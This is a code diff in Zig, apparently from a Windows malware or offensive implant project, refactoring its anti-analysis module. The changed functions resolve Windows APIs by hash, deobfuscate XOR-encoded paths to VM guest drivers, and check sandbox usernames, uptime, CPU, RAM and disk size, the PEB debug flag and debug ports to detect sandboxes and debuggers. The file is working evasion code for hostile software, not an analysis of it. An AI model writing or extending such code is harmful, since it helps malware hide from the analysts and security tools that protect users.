@@ -1,13 +1,12 @@
 const std = @import("std");
 const common = @import("../common.zig");
-const hash = @import("../api/resolver.zig");
-const defs = @import("../api/definitions.zig");
+const resolver = @import("../api/resolver.zig");
+const defs = @import("../definitions/definitions.zig");
 const xor = @import("../storage/crypto.zig");
 const dbg = common.dbg;
-const windows = common.windows;
 
 pub fn verify_env() bool {
-    const pG_ENV: defs.G_ENV = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.additiveHash("GetEnvironmentVariableW")) orelse return false);
+    const pG_ENV: defs.KERNEL32.G_ENV = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.additiveHash("GetEnvironmentVariableW")) orelse return false);
     var buf: [256]u16 = undefined;
 
     // 1. Check for common sandbox usernames
@@ -81,7 +80,7 @@ pub fn verify_env() bool {
 }
 
 pub fn preflight() bool {
-    const pGTC = @as(defs.G_TICK, @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GETTICKCOUNT64) orelse return false));
+    const pGTC = @as(defs.KERNEL32.G_TICK, @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETTICKCOUNT64) orelse return false));
     if (pGTC() < 1000) {
         dbg("System uptime too low (preflight)", .{});
         return false;
@@ -90,7 +89,7 @@ pub fn preflight() bool {
 }
 
 pub fn checkPebQuick() bool {
-    if (hash.getPEB().BeingDebugged != 0) {
+    if (resolver.getPEB().BeingDebugged != 0) {
         dbg("PEB BeingDebugged is set (quick check)", .{});
         return false;
     }
@@ -138,23 +137,23 @@ pub fn is_any_vm_guest() bool {
 }
 
 pub fn sandbox_check() bool {
-    const pGSI: defs.G_S_INFO = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GETSYSTEMINFO) orelse return false);
-    const pGMS: defs.G_M_STAT = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GLOBALMEMORYSTATUSEX) orelse return false);
-    const pGDF: defs.G_D_FREE = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GETDISKFREESPACEEXW) orelse return false);
-    const pGTC: defs.G_TICK = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_GETTICKCOUNT64) orelse return false);
-    const pCF: defs.CREATE_FILE = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_CREATEFILEW) orelse return false);
-    const pCH: defs.C_HANDLE = @ptrCast(hash.resolveAPI(hash.H_KERNEL32, hash.H_CLOSEHANDLE) orelse return false);
+    const pGSI: defs.KERNEL32.G_S_INFO = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETSYSTEMINFO) orelse return false);
+    const pGMS: defs.KERNEL32.G_M_STAT = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GLOBALMEMORYSTATUSEX) orelse return false);
+    const pGDF: defs.KERNEL32.G_D_FREE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETDISKFREESPACEEXW) orelse return false);
+    const pGTC: defs.KERNEL32.G_TICK = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_GETTICKCOUNT64) orelse return false);
+    const pCF: defs.KERNEL32.CREATE_FILE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_CREATEFILEW) orelse return false);
+    const pCH: defs.KERNEL32.C_HANDLE = @ptrCast(resolver.resolveAPI(defs.HASHES.H_KERNEL32, defs.HASHES.H_CLOSEHANDLE) orelse return false);
 
     // 1. Realistic Resource Check (Lowered requirements)
-    var si: defs.SYSTEM_INFO = undefined;
+    var si: defs.KERNEL32.SYSTEM_INFO = undefined;
     pGSI(&si);
     if (si.dwNumberOfProcessors < 2) {
         dbg("Fail: CPU cores = {d} (requires 2)", .{si.dwNumberOfProcessors});
         return false;
     }
 
-    var ms: defs.MEMORYSTATUSEX = undefined;
-    ms.dwLength = @sizeOf(defs.MEMORYSTATUSEX);
+    var ms: defs.KERNEL32.MEMORYSTATUSEX = undefined;
+    ms.dwLength = @sizeOf(defs.KERNEL32.MEMORYSTATUSEX);
     if (pGMS(&ms) != 0 and ms.ullTotalPhys < 2 * 1024 * 1024 * 1024) {
         dbg("Fail: RAM < 2GB", .{});
         return false;
@@ -191,7 +190,7 @@ pub fn sandbox_check() bool {
     
     inline for (.{s_d1, s_d2, s_d3, s_d4}) |s| {
         const h = pCF(xor.deobf(s.len, s, 0x47, &b_path), 0x80000000, 1 | 2 | 4, null, 3, 0, null);
-        if (h != @as(windows.HANDLE, @ptrFromInt(0xFFFFFFFFFFFFFFFF))) {
+        if (h != @as(common.windows.HANDLE, @ptrFromInt(0xFFFFFFFFFFFFFFFF))) {
             _ = pCH(h);
             dbg("Fail: Guest driver detected (Inside VM)", .{});
             return false;
@@ -204,7 +203,7 @@ pub fn sandbox_check() bool {
     
     inline for (.{s_c1, s_c2}) |s| {
         const h = pCF(xor.deobf(s.len, s, 0x48, &b_path), 0x80000000, 1 | 2 | 4, null, 3, 0, null);
-        if (h != @as(windows.HANDLE, @ptrFromInt(0xFFFFFFFFFFFFFFFF))) {
+        if (h != @as(common.windows.HANDLE, @ptrFromInt(0xFFFFFFFFFFFFFFFF))) {
             _ = pCH(h);
             dbg("Fail: Guest communication channel detected", .{});
             return false;
@@ -215,7 +214,7 @@ pub fn sandbox_check() bool {
 }
 
 pub fn is_debugged() bool {
-    const peb = hash.getPEB();
+    const peb = resolver.getPEB();
     if (peb.BeingDebugged != 0) {
         dbg("PEB BeingDebugged is set", .{});
         return true;
@@ -225,7 +224,7 @@ pub fn is_debugged() bool {
         return true;
     }
 
-    const pNtQIP: defs.NT_QIP = @ptrCast(hash.resolveAPI(hash.H_NTDLL, hash.H_NTQUERYINFORMATIONPROCESS) orelse return false);
+    const pNtQIP: defs.NTDLL.NT_QIP = @ptrCast(resolver.resolveAPI(defs.HASHES.H_NTDLL, defs.HASHES.H_NTQUERYINFORMATIONPROCESS) orelse return false);
 
     var debug_port: usize = 0;
     if (pNtQIP(@ptrFromInt(0xFFFFFFFFFFFFFFFF), 7, &debug_port, @sizeOf(usize), null) == 0 and debug_port != 0) {
@@ -233,8 +232,8 @@ pub fn is_debugged() bool {
         return true;
     }
 
-    var debug_obj: ?windows.HANDLE = null;
-    if (pNtQIP(@ptrFromInt(0xFFFFFFFFFFFFFFFF), 0x1E, @ptrCast(&debug_obj), @sizeOf(windows.HANDLE), null) == 0 and debug_obj != null) {
+    var debug_obj: ?common.windows.HANDLE = null;
+    if (pNtQIP(@ptrFromInt(0xFFFFFFFFFFFFFFFF), 0x1E, @ptrCast(&debug_obj), @sizeOf(common.windows.HANDLE), null) == 0 and debug_obj != null) {
         dbg("DebugObject detected", .{});
         return true;
     }
